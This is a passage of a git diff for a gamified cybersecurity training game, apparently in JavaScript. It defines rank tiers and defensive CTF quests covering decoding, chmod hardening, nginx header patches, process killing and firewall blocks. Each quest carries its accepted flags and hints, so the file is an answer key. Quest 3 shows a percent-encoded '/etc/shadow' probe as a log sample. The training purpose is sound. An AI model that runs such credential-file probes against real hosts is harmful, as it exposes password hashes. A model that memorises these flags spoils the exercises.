+  { rank: 1, title: 'RANK 1 // TIER-1 SOC ANALYST', minSolved: 25, minXp: 2500, reqEasy: 25, reqNormal: 0, reqHard: 0, reqElite: 0, unlock: 'SOC Analyst Badge + Full Sandbox Evidence Vault + Lab VPN Tunnel Ready' },
+  { rank: 2, title: 'RANK 2 // CYBER FOUNDATIONS SPECIALIST', minSolved: 65, minXp: 6500, reqEasy: 65, reqNormal: 0, reqHard: 0, reqElite: 0, unlock: 'PHASE 2 UNLOCKED: NORMAL/MEDIUM Tier (75 tasks) + 12 VPN Cyber-Range VMs + 50 Bug Bounty Cases' },
+  { rank: 3, title: 'RANK 3 // NETWORK & WEB DEFENDER (MIRAGE)', minSolved: 100, minXp: 13500, reqEasy: 65, reqNormal: 35, reqHard: 0, reqElite: 0, unlock: 'SECTOR MIRAGE (V-Display, VPN/WG Lab Hub, CyberRange Lab v1.0, CyberBrowser v4.0, World Preview)' },
+  { rank: 4, title: 'RANK 4 // BLUE-TEAM SECURITY ENGINEER', minSolved: 140, minXp: 21500, reqEasy: 65, reqNormal: 75, reqHard: 0, reqElite: 0, unlock: 'PHASE 3 UNLOCKED: HARD Tier (60 tasks) + Reversing, Binary Defense, Cloud/K8s & Mobile/HW Labs' },
+  { rank: 5, title: 'RANK 5 // DFIR INCIDENT RESPONDER', minSolved: 170, minXp: 32000, reqEasy: 65, reqNormal: 75, reqHard: 30, reqElite: 0, unlock: 'DFIR Forensics, Stego & Cloud Hardening Seal' },
+  { rank: 6, title: 'RANK 6 // SENIOR THREAT HUNTER', minSolved: 200, minXp: 42500, reqEasy: 65, reqNormal: 75, reqHard: 60, reqElite: 0, unlock: 'PHASE 4 UNLOCKED: ELITE Tier (50 Apex Boss tasks across all 9 CTF Categories)' },
+  { rank: 7, title: 'RANK 7 // ADVERSARY DEFENSE SPECIALIST', minSolved: 216, minXp: 50500, reqEasy: 65, reqNormal: 75, reqHard: 60, reqElite: 16, unlock: 'Red/Blue Adversary Defense Seal' },
+  { rank: 8, title: 'RANK 8 // PRINCIPAL SECURITY ARCHITECT', minSolved: 233, minXp: 59000, reqEasy: 65, reqNormal: 75, reqHard: 60, reqElite: 33, unlock: 'Zero-Trust Enterprise Architect Seal' },
+  { rank: 9, title: 'RANK 9 // CISO GRANDMASTER WHITE-HAT', minSolved: 250, minXp: 67500, reqEasy: 65, reqNormal: 75, reqHard: 60, reqElite: 50, unlock: 'ALL 250/250 CONQUERED — FULL UNRESTRICTED WORLD CYBER-INTEL UNLOCKED!' }
 ];
 
 const TIER_META = {
-  easy:   { label: 'EASY',   xp: 100, reqRank: 0, range: '55 Tasks' },
-  normal: { label: 'NORMAL', xp: 200, reqRank: 2, range: '63 Tasks' },
-  hard:   { label: 'HARD',   xp: 350, reqRank: 4, range: '51 Tasks' },
-  elite:  { label: 'ELITE',  xp: 500, reqRank: 6, range: '41 Tasks' }
+  easy:   { label: 'EASY',   xp: 100, reqRank: 0, range: '65 Tasks' },
+  normal: { label: 'NORMAL', xp: 200, reqRank: 2, range: '75 Tasks' },
+  hard:   { label: 'HARD',   xp: 350, reqRank: 4, range: '60 Tasks' },
+  elite:  { label: 'ELITE',  xp: 500, reqRank: 6, range: '50 Tasks' }
 };
 
-function makeQuest(num, tier, domain, title, prompt, answers, hint, toolHint, lesson) {
+const FEEL_BY_TIER = {
+  easy:   ['Warmup', 'Field Ready'],
+  normal: ['Tactical', 'Solid Logic'],
+  hard:   ['Challenging', 'Hardcore'],
+  elite:  ['Brutal', 'Apex Boss']
+};
+
+/**
+ * Helper to create an un-Googleable hands-on mission.
+ * extra = { category, missionType ('live-action'|'lab-ctf'), actionPatterns: [regexStr...], actionExample, difficultyFeel }
+ */
+function makeQuest(num, tier, domain, title, prompt, answers, hint, toolHint, lesson, extra = {}) {
   const meta = TIER_META[tier];
+  const category = extra.category || inferCategory(domain, toolHint);
+  const missionType = extra.missionType || (extra.actionPatterns && extra.actionPatterns.length ? 'live-action' : 'lab-ctf');
+  const feelList = FEEL_BY_TIER[tier] || ['Tactical'];
+  const difficultyFeel = extra.difficultyFeel || feelList[num % feelList.length];
   return {
     num,
     id: `CTF-${String(num).padStart(3, '0')}`,
@@ -97,1320 +1069,1863 @@ function makeQuest(num, tier, domain, title, prompt, answers, hint, toolHint, le
     tierLabel: meta.label,
     xp: meta.xp,
     reqRank: meta.reqRank,
+    category,
     domain,
+    missionType,
+    difficultyFeel,
     title,
     prompt,
     answers: answers.map((a) => String(a).toLowerCase().trim()),
+    actionPatterns: Array.isArray(extra.actionPatterns) ? extra.actionPatterns : [],
+    actionExample: extra.actionExample || '',
     hint,
     toolHint,
     lesson
   };
 }
 
+function inferCategory(domain, toolHint) {
+  const d = `${domain} ${toolHint}`.toLowerCase();
+  if (d.includes('stego') || d.includes('exif') || d.includes('binwalk')) return 'Stego';
+  if (d.includes('revers') || d.includes('objdump') || d.includes('decompile')) return 'Reversing';
+  if (d.includes('pwn') || d.includes('binary') || d.includes('checksec') || d.includes('gdb')) return 'Pwn';
+  if (d.includes('mobile') || d.includes('hardware') || d.includes('apk') || d.includes('firmware') || d.includes('iot')) return 'Mobile & Hardware';
+  if (d.includes('osint') || d.includes('whois') || d.includes('tls-cert') || d.includes('git-log')) return 'OSINT';
+  if (d.includes('crypto') || d.includes('codec') || d.includes('xor') || d.includes('vigenere') || d.includes('hmac') || d.includes('b64') || d.includes('b32') || d.includes('rot') || d.includes('morse')) return 'Crypto';
+  if (d.includes('web') || d.includes('bounty') || d.includes('owasp') || d.includes('curl') || d.includes('dirb') || d.includes('webserver')) return 'Web';
+  if (d.includes('dfir') || d.includes('forens') || d.includes('pcap') || d.includes('edr') || d.includes('mitre') || d.includes('log') || d.includes('ad') || d.includes('windows')) return 'Forensics';
+  return 'Misc';
+}
+
+/* ==================== ALL 250 UN-GOOGLEABLE HANDS-ON MISSIONS ==================== */
 const QUESTS = [
   /* ==================== TIER 1: EASY (001 - 025) — +100 XP ==================== */
   makeQuest(1, 'easy', 'SOC & Crypto', 'Intercepted Base64 Auth Header',
-    `SOC Alert -> Suspicious HTTP header captured: "X-Trace-Token: ${b64('FS{SIGNAL_BREACH}')}". Decode this Base64 token and submit the flag.`,
+    `[CRYPTO LAB] SOC Alert captured suspicious header "X-Trace-Token: ${b64('FS{SIGNAL_BREACH}')}". Decode it offline with "b64dec" (or open "codec") and submit the exact FS{...} flag.`,
     ['fs{signal_breach}', 'signal_breach'],
-    'Use built-in command: b64dec <token>', 'b64dec',
-    'Base64 is encoding, never encryption. Always inspect encoded headers during HTTP log triage.'),
+    'Run: b64dec RlN7U0lHTkFMX0JSRUFDSH0=  then submit: flag FS{SIGNAL_BREACH}', 'b64dec',
+    'Base64 is encoding, never encryption — decode intercepted tokens offline without leaking data to external sites.',
+    { category: 'Crypto' }),
 
   makeQuest(2, 'easy', 'SOC & Crypto', 'Hex-Encoded C2 Beacon Tag',
-    `Firewall log captured hex payload: "${hex('ZERO_TRUST')}". Convert the hexadecimal bytes to ASCII text.`,
-    ['zero_trust', 'fs{zero_trust}'],
-    'Run built-in tool: hex2txt <hex>', 'hex2txt',
-    'Attackers frequently hex-encode short beacon markers to bypass naive ASCII string rules.'),
+    `[CRYPTO LAB] Firewall log captured hex payload: "${hex('FS{ZERO_TRUST_02}')}". Convert the hexadecimal bytes to ASCII text using "hex2txt" and submit the flag.`,
+    ['fs{zero_trust_02}', 'zero_trust_02'],
+    'Run: hex2txt <hex>  then submit: flag <decoded>', 'hex2txt',
+    'Attackers hex-encode short beacon markers to evade naive ASCII string rules.',
+    { category: 'Crypto' }),
 
-  makeQuest(3, 'easy', 'Web & OWASP', 'URL-Encoded Directory Probe',
-    `Nginx access log shows encoded probe: "${urlEnc('etc/shadow')}". Decode the percent-encoded string.`,
+  makeQuest(3, 'easy', 'Web & Forensics', 'Nginx Access Log Percent-Decode Hunt',
+    `[WEB FORENSICS] Inspect "/var/log/nginx/access.log" using "cat /var/log/nginx/access.log" — find the percent-encoded path on line 1 ("${urlEnc('etc/shadow')}") and decode it via "urldec"!`,
     ['etc/shadow', '/etc/shadow'],
-    'Use built-in command: urldec <string>', 'urldec',
-    'WAF bypass attempts often percent-encode slashes and filenames; normalize logs before matching signatures.'),
+    'Run: cat /var/log/nginx/access.log -> urldec %65%74%63%2F%73%68%61%64%6F%77', 'cat',
+    'Normalize URL percent-encoding before matching web logs against intrusion detection rules.',
+    { category: 'Web' }),
 
   makeQuest(4, 'easy', 'SOC & Crypto', 'ROT13 Phishing Dropper Note',
-    `Analyst recovered obfuscated script note: "${caesar('DEFEND_LINUX', 13)}". Decode this ROT13 string.`,
-    ['defend_linux', 'fs{defend_linux}'],
-    'Run built-in command: rot13 <text>', 'rot13',
-    'ROT13 shifts each Latin letter by 13 places; applying it twice restores the original plaintext.'),
+    `[CRYPTO LAB] Analyst recovered obfuscated script note: "${caesar('FS{DEFEND_LINUX_04}', 13)}". Decode this ROT13 payload offline via "rot13".`,
+    ['fs{defend_linux_04}', 'defend_linux_04'],
+    'Run: rot13 <ciphertext>', 'rot13',
+    'ROT13 shifts each Latin letter by 13 places; applying it twice restores the original plaintext.',
+    { category: 'Crypto' }),
 
-  makeQuest(5, 'easy', 'Network Forensics', 'Encrypted SSH Default Port',
-    'Your hardening playbook blocks unused TCP ports on a new Debian server. What is the standard IANA TCP port number for SSH?',
-    ['22', 'tcp/22', 'port 22'],
-    'Standard Secure Shell remote administration port.', 'status',
-    'Always move or firewall TCP/22 with key-only Ed25519 authentication and fail2ban rate limiting.'),
+  makeQuest(5, 'easy', 'Network Recon', 'Live Stealth SSH Port Discovery',
+    '[LIVE RECON] An operator moved OpenSSH off its default port on workstation-01 & lab-vault-01. Run "ss -tulnp" (or "cat /etc/ssh/sshd_config") to discover the REAL stealth SSH listening port and its FS{...} audit token!',
+    ['fs{socket_ssh_2294}', 'fs{sshd_port_2294}', '2294'],
+    'Run: ss -tulnp  OR  cat /etc/ssh/sshd_config to find the hidden port & FS{...} flag!', 'ss',
+    'Checking live listening sockets ("ss -tulnp") reveals real service ports instead of guessing defaults.',
+    { category: 'Forensics' }),
 
-  makeQuest(6, 'easy', 'Network Forensics', 'WireGuard VPN UDP Port',
-    'You are configuring a strict ufw egress policy for WireGuard VPN tunnels. What is WireGuard\'s standard default UDP listening port?',
-    ['51820', 'udp/51820', 'port 51820'],
-    'Five-digit port in the 51xxx range used by WireGuard.', 'status',
-    'WireGuard operates silently over UDP/51820 and drops unauthenticated packets without replying.'),
+  makeQuest(6, 'easy', 'VPN & Network', 'WireGuard Config Audit Extraction',
+    '[LIVE CONFIG AUDIT] Inspect "/etc/wireguard/wg0.conf" with "cat /etc/wireguard/wg0.conf" to audit the Cyber-Range peer endpoint and capture the hidden # AUDIT_FLAG=... embedded inside.',
+    ['fs{wg_split_51820}'],
+    'Run: cat /etc/wireguard/wg0.conf and read the # AUDIT_FLAG line.', 'cat',
+    'Always audit WireGuard configs for strict split-tunnel AllowedIPs and private tunnel DNS.',
+    { category: 'Misc' }),
 
-  makeQuest(7, 'easy', 'Web & OWASP', 'Force HTTPS Transport Header',
-    'Which 4-letter HTTP response header acronym instructs browsers to connect strictly over HTTPS and prevents SSL-stripping downgrades?',
-    ['hsts', 'strict-transport-security'],
-    'Short for HTTP Strict Transport Security.', 'status',
-    'HSTS with includeSubDomains and preload stops man-in-the-middle HTTP downgrade attacks automatically.'),
+  makeQuest(7, 'easy', 'Web Hardening', 'Live HTTP Header Audit & HSTS Patch',
+    '[⚡ LIVE ACTION] Probe "curl -i http://10.10.14.11/" to inspect its response headers — Strict-Transport-Security is MISSING! Harden Nginx LIVE right now by running "patch nginx hsts=on" (auto-captures flag!).',
+    ['fs{patch_nginx_hsts}', 'hsts'],
+    'Step 1: curl -i http://10.10.14.11/  |  Step 2: Execute live command: patch nginx hsts=on', 'patch',
+    'Enforcing HSTS (Strict-Transport-Security) stops SSL-stripping downgrade attacks at the browser level.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+nginx\\s+hsts(=on)?$'], actionExample: 'patch nginx hsts=on' }),
 
-  makeQuest(8, 'easy', 'Web & OWASP', 'Script Injection Defense Header',
-    'Which 3-letter HTTP security header restricts allowed JavaScript origins (e.g., script-src \'self\') to stop Cross-Site Scripting (XSS)?',
-    ['csp', 'content-security-policy'],
-    'Short for Content Security Policy.', 'status',
-    'A strict CSP without unsafe-inline blocks injected XSS payloads even if a template bug exists.'),
+  makeQuest(8, 'easy', 'Web Hardening', 'Live Content-Security-Policy Hardening',
+    '[⚡ LIVE ACTION] Audit "/etc/nginx/nginx.conf" via "cat /etc/nginx/nginx.conf" — XSS protection header CSP is missing! Deploy strict CSP LIVE using "patch nginx csp=strict" (no "flag" command needed!).',
+    ['fs{patch_nginx_csp}', 'csp'],
+    'Step 1: cat /etc/nginx/nginx.conf  |  Step 2: Execute live command: patch nginx csp=strict', 'patch',
+    'A strict Content-Security-Policy without unsafe-inline blocks injected XSS scripts automatically.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+nginx\\s+csp(=strict|=on)?$'], actionExample: 'patch nginx csp=strict' }),
 
-  makeQuest(9, 'easy', 'Linux & Kernel', 'Private SSH Key Octal Mode',
-    'OpenSSH refuses to use ~/.ssh/id_ed25519 if group or world users can read it. What 3-digit chmod octal gives owner read+write only (rw-------)?',
-    ['600', '0600'],
-    'Test with built-in tool: chmod 600', 'chmod',
-    'Owner read(4)+write(2)=6 and zero permissions for group/others protects private keys on multi-user hosts.'),
+  makeQuest(9, 'easy', 'Linux Hardening', 'Live Private SSH Key Permission Lock',
+    '[⚡ LIVE ACTION] OpenSSH rejected your analyst key because permissions are too open! Run "ls -la ~/.ssh" to see the exposed file, then lock it down LIVE with "chmod <mode> ~/.ssh/id_ed25519" so ONLY owner has rw-------!',
+    ['fs{ssh_key_locked_600}'],
+    'Step 1: ls -la ~/.ssh  |  Step 2: Run live command: chmod 600 ~/.ssh/id_ed25519', 'chmod',
+    'Running chmod 600 ~/.ssh/id_ed25519 prevents any other local user from reading your private SSH key.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^chmod\\s+0?600\\s+(~|\\$home|/home/analyst)?/?\\.ssh/id_ed25519$'], actionExample: 'chmod 600 ~/.ssh/id_ed25519' }),
 
-  makeQuest(10, 'easy', 'Linux & Kernel', 'Executable Script Octal Mode',
-    'What 3-digit chmod octal grants owner full rwx and group/others read+execute (rwxr-xr-x) for a standard Linux CLI script?',
-    ['755', '0755'],
-    'Test with built-in tool: chmod 755', 'chmod',
-    '755 prevents non-root users from tampering with shared executables while allowing normal execution.'),
+  makeQuest(10, 'easy', 'Linux Hardening', 'Live World-Writable Deploy Script Lock',
+    '[⚡ LIVE ACTION] Audit "/home/analyst" with "ls -la ~" — notice "deploy.sh" is mode 0777 (world-writable!). Lock it down LIVE to rwxr-xr-x using "chmod <mode> ~/deploy.sh"!',
+    ['fs{deploy_script_755}'],
+    'Step 1: ls -la ~  |  Step 2: Run live command: chmod 755 ~/deploy.sh', 'chmod',
+    'World-writable scripts (0777) enable instant local privilege escalation — lock executables to 0755.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^chmod\\s+0?755\\s+(~|\\$home|/home/analyst)?/?deploy\\.sh$'], actionExample: 'chmod 755 ~/deploy.sh' }),
 
-  makeQuest(11, 'easy', 'SOC & Crypto', 'Binary Telemetry Recovery',
-    `Sensor dump emitted 8-bit ASCII binary: "${toBin('SOC24')}". Convert this binary stream to text.`,
-    ['soc24'],
-    'Use built-in tool: bin2txt <bits>', 'bin2txt',
-    'Binary dumps appear in raw protocol captures and embedded firmware diagnostics.'),
+  makeQuest(11, 'easy', 'SOC & Crypto', 'Binary Telemetry Stream Recovery',
+    `[CRYPTO LAB] Sensor dump emitted 8-bit ASCII binary: "${toBin('FS{BIN_SOC24}')}". Convert this binary stream to text offline using "bin2txt".`,
+    ['fs{bin_soc24}', 'bin_soc24'],
+    'Run: bin2txt <bits>', 'bin2txt',
+    'Binary dumps appear in raw protocol captures and embedded firmware diagnostics.',
+    { category: 'Crypto' }),
 
-  makeQuest(12, 'easy', 'SOC & Crypto', 'Atbash Mirror Cipher',
-    `Incident note uses A<->Z mirror substitution: "${atbash('FIREWALL')}". Decrypt the Atbash cipher.`,
-    ['firewall'],
-    'Run built-in command: atbash <text>', 'atbash',
-    'Atbash maps A->Z, B->Y, C->X; recognizing monoalphabetic ciphers speeds up CTF and obfuscation triage.'),
+  makeQuest(12, 'easy', 'SOC & Crypto', 'Atbash Mirror Cipher Recovery',
+    `[CRYPTO LAB] Incident note uses A<->Z mirror substitution: "${atbash('FS{ATBASH_WALL}')}". Decrypt the Atbash cipher using "atbash".`,
+    ['fs{atbash_wall}', 'atbash_wall'],
+    'Run: atbash <ciphertext>', 'atbash',
+    'Recognizing classical monoalphabetic substitutions accelerates rapid obfuscation triage.',
+    { category: 'Crypto' }),
 
-  makeQuest(13, 'easy', 'Network Forensics', 'DNS Standard Port',
-    'To enforce DNS-over-HTTPS (DoH) and stop plain DNS leaks, you block legacy unencrypted DNS egress. Which UDP/TCP port handles classic DNS?',
-    ['53', 'udp/53', 'tcp/53', 'port 53'],
-    'Classic Domain Name System lookup port under 100.', 'status',
-    'Blocking outbound UDP/53 forces endpoints to use encrypted DNS-over-HTTPS (443) or DNS-over-TLS (853).'),
+  makeQuest(13, 'easy', 'Forensics & PCAP', 'Live DNS Exfiltration PCAP Reconstruction',
+    '[FORENSICS LAB] Inspect the captured packet stream using "pcap dns_exfil.pcap"! Reassemble the 3 leftmost hex DNS labels (01 + 02 + 03) and decode them with "hex2txt" to capture the covert flag!',
+    ['fs{dns_tunnel_53}'],
+    'Step 1: pcap dns_exfil.pcap  |  Step 2: hex2txt 46537b444e535f54554e4e454c5f35337d', 'pcap',
+    'Blocking direct outbound UDP/53 and monitoring high-entropy DNS labels stops covert DNS tunneling.',
+    { category: 'Forensics' }),
 
-  makeQuest(14, 'easy', 'Network Forensics', 'HTTPS TLS Default Port',
-    'What standard TCP port carries encrypted HTTPS web traffic and DNS-over-HTTPS (DoH)?',
-    ['443', 'tcp/443', 'port 443'],
-    'Standard TLS web port.', 'status',
-    'Always inspect TLS SNI and JA3/JA4 fingerprints on TCP/443 because malware frequently blends into HTTPS.'),
+  makeQuest(14, 'easy', 'Forensics & PCAP', 'Live TLS 1.3 & JA4 Downgrade PCAP Hunt',
+    '[FORENSICS LAB] Inspect "pcap tls_c2.pcap" to catch a legacy TLS downgrade cipher alongside PQC handshakes — submit the exact FS{...} flag captured in the trace!',
+    ['fs{tls13_pqc_ja4}'],
+    'Run: pcap tls_c2.pcap and read the FLAG field.', 'pcap',
+    'Enforcing TLS 1.3 + inspecting JA4 fingerprints exposes legacy RC4/CBC downgrade anomalies.',
+    { category: 'Forensics' }),
 
-  makeQuest(15, 'easy', 'Web & OWASP', 'Prevent Clickjacking Framing',
-    'Which legacy HTTP header (or CSP directive frame-ancestors) stops attackers from embedding your login page inside an invisible iframe? Give the header name or 3-letter shorthand (XFO).',
-    ['x-frame-options', 'xfo', 'frame-ancestors'],
-    'Starts with X-Frame-... (or 3 letters XFO).', 'status',
-    'Clickjacking tricks users into clicking hidden UI buttons; set frame-ancestors \'none\' or X-Frame-Options: DENY.'),
+  makeQuest(15, 'easy', 'Web Hardening', 'Live Anti-Clickjacking Framing Patch',
+    '[⚡ LIVE ACTION] Run "curl -i http://10.10.14.11/" — X-Frame-Options is missing, leaving login open to clickjacking! Harden Nginx LIVE via "patch nginx xfo=deny"!',
+    ['fs{patch_nginx_xfo}'],
+    'Execute live command: patch nginx xfo=deny', 'patch',
+    'Setting X-Frame-Options: DENY and CSP frame-ancestors \'none\' kills invisible iframe clickjacking.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+nginx\\s+(xfo(=deny)?|frame-ancestors)$'], actionExample: 'patch nginx xfo=deny' }),
 
-  makeQuest(16, 'easy', 'Email & Phishing', 'Sender IP Authorization Record',
-    'Which 3-letter DNS TXT record standard lists authorized mail server IPs allowed to send email for your domain?',
-    ['spf', 'sender policy framework'],
-    'Short for Sender Policy Framework.', 'status',
-    'SPF + DKIM + DMARC with p=reject stops spoofed phishing emails impersonating your domain.'),
+  makeQuest(16, 'easy', 'OSINT & DNS', 'Live Passive DNS SPF Record Hunt',
+    '[OSINT LAB] Query the virtual domain "mirage.fs.local" using "dig mirage.fs.local" (or "cat /lab/evidence/dns_zone.txt") to verify its authorized mail sender SPF TXT record and extract its FS{...} flag!',
+    ['fs{osint_spf_42}', 'fs{spf_rec_42}'],
+    'Run: dig mirage.fs.local  and read the SPF TXT line.', 'dig',
+    'Inspecting SPF TXT records reveals authorized mail relays and spoofing gaps during domain OSINT.',
+    { category: 'OSINT' }),
 
-  makeQuest(17, 'easy', 'Email & Phishing', 'Cryptographic Email Signing',
-    'Which 4-letter email authentication protocol attaches a cryptographic RSA/Ed25519 signature header to verify messages were not altered in transit?',
-    ['dkim', 'domainkeys identified mail'],
-    '4-letter acronym paired with SPF and DMARC.', 'status',
-    'DKIM binds the email body and headers to the sending domain\'s public DNS key.'),
+  makeQuest(17, 'easy', 'OSINT & DNS', 'Live DKIM Ed25519 Selector Inspection',
+    '[OSINT LAB] Run "dig mirage.fs.local" and inspect the "selector1._domainkey" TXT record to verify cryptographic email signing and capture the FS{...} flag!',
+    ['fs{osint_dkim_ed}', 'fs{dkim_ed25519}'],
+    'Run: dig mirage.fs.local  and inspect the DKIM TXT entry.', 'dig',
+    'DKIM cryptographically binds headers and message bodies to the sending domain\'s DNS public key.',
+    { category: 'OSINT' }),
 
-  makeQuest(18, 'easy', 'Email & Phishing', 'Domain Spoofing Enforcement Policy',
-    'Which 5-letter DNS policy framework unifies SPF and DKIM alignment and tells receivers to quarantine or reject spoofed mail?',
-    ['dmarc'],
-    'Published at _dmarc.yourdomain.com.', 'status',
-    'Publishing v=DMARC1; p=reject; prevents brand impersonation across global mail providers.'),
+  makeQuest(18, 'easy', 'OSINT & DNS', 'Live DMARC Reject Policy Verification',
+    '[OSINT LAB] Query "dig mirage.fs.local" and inspect "_dmarc.mirage.fs.local" to verify spoof-rejection enforcement and extract its FS{...} flag!',
+    ['fs{osint_dmarc_rej}', 'fs{dmarc_reject}'],
+    'Run: dig mirage.fs.local  and inspect the _dmarc TXT record.', 'dig',
+    'Publishing v=DMARC1; p=reject; prevents threat actors from spoofing your brand email domain.',
+    { category: 'OSINT' }),
 
-  makeQuest(19, 'easy', 'SOC & Crypto', 'SHA-256 Digest Hex Length',
-    'You verify a CyberDeckOS release archive using sha256sum. How many hexadecimal characters are in a complete SHA-256 hash?',
-    ['64', '64 chars', '64 hex'],
-    '256 bits divided by 4 bits per hex digit.', 'hash',
-    'You can test this directly with "hash test" — SHA-256 always produces 64 hex characters (32 bytes).'),
+  makeQuest(19, 'easy', 'SOC & Crypto', 'Live SHA-256 Artifact Verification',
+    '[CRYPTO LAB] Compute the cryptographic digest of the evidence string "fs-chain-2027" using built-in "hash fs-chain-2027" and submit the first 10 lowercase hex characters!',
+    ['__HASH_Q19__'],
+    'Run: hash fs-chain-2027  and submit the first 10 hex characters of SHA-256.', 'hash',
+    'SHA-256 produces a deterministic 64-hex-character (256-bit) fingerprint for forensic evidence integrity.',
+    { category: 'Crypto' }),
 
-  makeQuest(20, 'easy', 'SOC & Crypto', 'Reversed Log Indicator',
-    `Suspicious script hides a domain backwards: "${rev('secure.cyberdeck.dev')}". Reverse the string to reveal the hostname.`,
-    ['secure.cyberdeck.dev'],
-    'Use built-in command: rev <text>', 'rev',
-    'Simple string reversal is commonly used in PowerShell and bash droppers to evade static IOC greps.'),
+  makeQuest(20, 'easy', 'SOC & Crypto', 'Reversed Malware C2 Domain Recovery',
+    `[CRYPTO LAB] Suspicious dropper hides a staging host backwards: "${rev('fs{rev_dropper_20}')}". Reverse it offline with "rev" to extract the flag!`,
+    ['fs{rev_dropper_20}'],
+    'Run: rev <string>', 'rev',
+    'String reversal is widely used in shell and PowerShell scripts to dodge static grep IOC scans.',
+    { category: 'Crypto' }),
 
-  makeQuest(21, 'easy', 'Network Forensics', 'SMB Lateral Movement Port',
-    'Ransomware operators love scanning LANs for exposed Windows File Sharing (SMB). Which TCP port does modern direct SMB use?',
-    ['445', 'tcp/445', 'port 445'],
-    'TCP port in the 440s targeted by EternalBlue and ransomware.', 'status',
-    'Never expose TCP/445 to the public internet and segment SMB internally behind strict firewall rules.'),
+  makeQuest(21, 'easy', 'Forensics & Incident Response', 'Live Rogue Beacon Process Termination',
+    '[⚡ LIVE ACTION] Run "ps aux" right now to hunt an active cryptominer/C2 beacon burning 89% CPU on workstation-01! Terminate the malicious PID LIVE with "kill -9 <pid>"!',
+    ['fs{beacon_pid_4821}'],
+    'Step 1: ps aux  (spot PID 4821 .xmr_beacon)  |  Step 2: kill -9 4821', 'kill',
+    'Hunting live process trees ("ps aux") and terminating active implants stops ongoing C2 exfiltration immediately.',
+    { category: 'Forensics', missionType: 'live-action', actionPatterns: ['^kill\\s+(-9\\s+)?4821$'], actionExample: 'kill -9 4821' }),
 
-  makeQuest(22, 'easy', 'Network Forensics', 'RDP Brute-Force Port',
-    'Automated botnets constantly brute-force exposed Windows Remote Desktop Protocol servers. What is RDP\'s default TCP port?',
-    ['3389', 'tcp/3389', 'port 3389'],
-    'Four-digit port starting with 33..', 'status',
-    'Always place RDP behind a WireGuard VPN or Zero-Trust tunnel — never expose TCP/3389 publicly.'),
+  makeQuest(22, 'easy', 'Forensics & Firewall', 'Live Attacker IP Firewall Block (auth.log)',
+    '[⚡ LIVE ACTION] Hunt the brute-force attacker IP inside "/var/log/auth.log" using "grep Failed /var/log/auth.log", then BLOCK that exact attacker IP LIVE using "ufw deny from <ip>" (or "nft drop <ip>")!',
+    ['fs{auth_brute_185}'],
+    'Step 1: grep Failed /var/log/auth.log  |  Step 2: ufw deny from 185.220.101.45', 'ufw',
+    'Correlating auth.log brute-force bursts directly into UFW/nftables drop rules halts active credential stuffing.',
+    { category: 'Misc', missionType: 'live-action', actionPatterns: ['^(ufw\\s+deny\\s+(from\\s+)?|nft\\s+drop\\s+|block-ip\\s+|iptables\\s+.*-s\\s+)185\\.220\\.101\\.45\\b'], actionExample: 'ufw deny from 185.220.101.45' }),
 
-  makeQuest(23, 'easy', 'Web & OWASP', 'Cookie JavaScript Protection Flag',
-    'Which cookie attribute blocks document.cookie JavaScript access so an XSS bug cannot steal a user\'s session cookie?',
-    ['httponly', 'http-only'],
-    'Two words combined: Http + Only.', 'status',
-    'Always pair HttpOnly, Secure, and SameSite=Strict/Lax on every authentication cookie.'),
+  makeQuest(23, 'easy', 'Web Hardening', 'Live Session Cookie HttpOnly Lock',
+    '[⚡ LIVE ACTION] Inspect "curl -i http://10.10.14.11/" — the Set-Cookie header for "fs_sess" is missing HttpOnly! Lock cookies LIVE by executing "patch cookie httponly"!',
+    ['fs{patch_cookie_httponly}'],
+    'Step 1: curl -i http://10.10.14.11/  |  Step 2: patch cookie httponly', 'patch',
+    'HttpOnly blocks document.cookie JavaScript reads so XSS bugs cannot steal session tokens.',
+    { category: 'Web', missionType: 'live-action', actionPatterns: ['^patch\\s+cookie\\s+httponly$'], actionExample: 'patch cookie httponly' }),
 
-  makeQuest(24, 'easy', 'SOC & Crypto', 'Caesar Shift +5 Recovery',
-    `SOC intercepted shifted alert label: "${caesar('BLUE_TEAM', 5)}". Shift backwards by 5 (or +21) to recover the original phrase.`,
-    ['blue_team'],
+  makeQuest(24, 'easy', 'SOC & Crypto', 'Caesar Shift +5 Log Recovery',
+    `[CRYPTO LAB] SOC intercepted shifted alert tag: "${caesar('FS{BLUE_TEAM_24}', 5)}". Shift backwards by 5 using "caesar -5" (or "caesar-brute") to capture the flag.`,
+    ['fs{blue_team_24}'],
     'Run: caesar -5 <text>', 'caesar',
-    'Caesar shifts preserve letter frequency and can be solved immediately by testing all 25 rotations.'),
+    'Testing all 25 rotations cracks monoalphabetic Caesar shifts in milliseconds.',
+    { category: 'Crypto' }),
 
-  makeQuest(25, 'easy', 'DFIR & Logs', 'Virtual Lab Briefing Check',
-    'Inspect the sandboxed file "signal_01.hex" using "cat signal_01.hex", unwrap Hex -> Base64 using "hex2txt" then "b64dec", and submit the recovered flag.',
+  makeQuest(25, 'easy', 'DFIR & Forensics', 'Chained Virtual Artifact Unwrap (signal_01.hex)',
+    '[FORENSICS LAB] Inspect "/lab/evidence/signal_01.hex" using "cat signal_01.hex", unwrap Hex -> Base64 using "hex2txt" then "b64dec", and capture the flag!',
     ['fs{signal_breach}', 'signal_breach'],
     'Chain: cat signal_01.hex -> hex2txt <hex> -> b64dec <b64>', 'cat',
-    'Chained encoding (Hex wrapping Base64) is a classic real-world log & payload obfuscation pattern.'),
+    'Chained Hex + Base64 encoding is a real-world log & loader obfuscation pattern.',
+    { category: 'Forensics' }),
 
   /* ==================== TIER 2: NORMAL (026 - 055) — +200 XP ==================== */
-  makeQuest(26, 'normal', 'Network Forensics', 'CIDR Broadcast Ceiling (/26)',
-    'WAF Alert -> Rogue scanner originated inside subnet 192.168.40.64/26 (see "cat waf_alert.log"). Compute the exact IPv4 broadcast address of this subnet.',
+  makeQuest(26, 'normal', 'Network Forensics', 'CIDR Broadcast Ceiling Hunt (/26)',
+    '[NETWORK LAB] Inspect "cat waf_alert.log" to find CONTAINED_SUBNET, then run "cidr <subnet>" to compute its exact IPv4 broadcast address!',
     ['192.168.40.127'],
-    'Run built-in tool: cidr 192.168.40.64/26', 'cidr',
-    'Accurate CIDR boundary calculation prevents accidentally blocking legitimate neighboring subnets in firewall rules.'),
+    'Run: cat waf_alert.log -> cidr 192.168.40.64/26', 'cidr',
